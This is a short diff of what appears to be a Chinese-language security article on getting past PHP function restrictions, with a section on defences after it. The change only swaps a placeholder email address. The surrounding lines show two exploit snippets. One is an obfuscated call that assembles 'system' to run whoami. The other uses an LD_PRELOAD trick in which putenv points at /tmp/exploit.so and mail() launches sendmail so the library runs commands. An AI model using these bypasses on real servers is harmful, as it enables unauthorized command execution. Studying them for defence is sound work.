@@ -208,7 +208,7 @@ implode('',array('s','y','s','t','e','m'))('whoami');
 ```php
 // 上传恶意.so（劫持geteuid函数，内部调用system()）
 putenv("LD_PRELOAD=/tmp/exploit.so");
-mail("<EMAIL-REDACTED>","test","test");  // mail()启动sendmail进程 -> 加载.so -> 执行命令
+mail("a@a.com","test","test");  // mail()启动sendmail进程 -> 加载.so -> 执行命令
 ```
 
 ### 3.5 防御措施
